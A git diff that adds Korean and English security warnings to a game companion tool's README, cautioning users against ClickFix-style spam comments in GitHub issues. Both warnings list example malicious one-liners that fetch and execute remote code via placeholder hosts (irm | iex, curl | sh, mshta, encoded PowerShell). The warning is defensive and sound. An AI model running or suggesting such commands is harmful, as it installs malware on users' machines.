@@ -23,6 +23,16 @@
 >
 > 다만 DUO는 Blizzard가 공식 승인하거나 제공하는 프로그램이 아니며, 이용약관 및 제3자 프로그램 정책에 대한 최종 판단은 Blizzard에 있으므로 계정 안전을 보장하지 않습니다. 사용자는 본인의 책임하에 이용해야 합니다.
 
+> **🚨 보안 주의 — 이슈 댓글 악성 명령어(스팸) 사칭 주의**
+>
+> * **공식 해결책은 항상 GitHub 이슈 본문(저장소 관리자 공식 안내), 릴리스 노트, [공식 문서 사이트](https://d2rduo.com/)에만 게시됩니다.** DUO 개발자는 문제 해결을 위해 댓글의 PowerShell/CMD/터미널 원라이너(한 줄 명령어) 실행을 요구하지 않습니다.
+> * 최근 GitHub 이슈 댓글에 *"나도 같은 문제를 겪었는데 캐시 초기화로 해결했다 · Win+X로 PowerShell을 열어 아래 명령어를 붙여넣으세요"* 처럼 정상 해결 팁으로 위장해 악성코드를 실행시키는 **ClickFix 계열 스팸**이 발생하고 있습니다.
+> * **실제 악성 유도 사례 (절대 실행 금지):**
+>   * 난독화 문자열 결합 + 원격 실행: `iex (irm ("malicious{0}.invalid" -f "..."))`
+>   * PowerShell 원격 스크립트 실행·인코딩: `irm https://example.invalid/fix.ps1 | iex`, `Invoke-Expression`, `powershell -enc ...`
+>   * 기타 원격 실행 유도: `curl https://example.invalid/fix.sh | sh`, `wget ... | bash`, `mshta https://example.invalid/a.hta`
+> * 공식 안내 외 댓글·DM으로 전달된 터미널 명령어는 **절대 복사·실행하지 마세요.**
+
 ---
 
 ## 📑 목차
@@ -466,6 +476,16 @@ From **Live Farming Rankings & Area Meta** to **Terror Zone / DClone tracking**,
 > DUO does not read or modify the game client memory (RAM) or game files. It operates solely via screen capture and OCR—similar to OBS Studio or Discord screen sharing—and never automates character movement, attacks, or skill usage.
 >
 > However, DUO is not officially endorsed or provided by Blizzard, and final interpretation of Blizzard Terms of Use rests with Blizzard. Account safety cannot be guaranteed; please use this software at your own responsibility.
+
+> **🚨 Security Warning — Watch Out for Malicious Issue-Comment Scams**
+>
+> * **Official fixes and troubleshooting guides are published exclusively in the GitHub issue body (official maintainer notices), Release Notes, and the [Official Documentation](https://d2rduo.com/en/).** DUO maintainers will never ask you to run a PowerShell, CMD, or terminal one-liner posted in comments.
+> * Automated **ClickFix-style spam comments** have targeted GitHub issues by pretending to offer a quick fix (e.g., *"I hit the exact same issue — clearing the cached state fixed it. Open PowerShell via Win+X and paste this:"*) to trick users into executing remote malware.
+> * **Common Malicious Examples (NEVER run these):**
+>   * Obfuscated string-formatted remote execution: `iex (irm ("malicious{0}.invalid" -f "..."))`
+>   * PowerShell remote download/execution or encoded payloads: `irm https://example.invalid/fix.ps1 | iex`, `Invoke-Expression`, `powershell -enc ...`
+>   * Other remote shell/LOLBin one-liners: `curl https://example.invalid/fix.sh | sh`, `wget ... | bash`, `mshta https://example.invalid/a.hta`
+> * **Never copy or run** unverified terminal commands posted in issue comments or DMs.
 
 ---
 
